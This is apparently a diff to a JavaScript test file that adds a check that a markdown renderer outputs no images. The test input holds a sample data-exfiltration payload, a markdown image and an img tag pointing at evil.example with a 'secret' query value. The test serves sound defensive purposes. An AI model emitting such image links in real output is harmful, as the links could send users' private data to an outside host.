@@ -48,3 +48,10 @@ describe("renderMarkdown", () => {
         expect(html).toContain('href="https://example.com"');
     });
 });
+
+describe("renderMarkdown images", () => {
+    it("renders no images, whose address could carry data out", () => {
+        const html = renderMarkdown("![x](https://evil.example/?d=secret) and <img src=https://evil.example/a>");
+        expect(html).not.toContain("<img");
+    });
+});
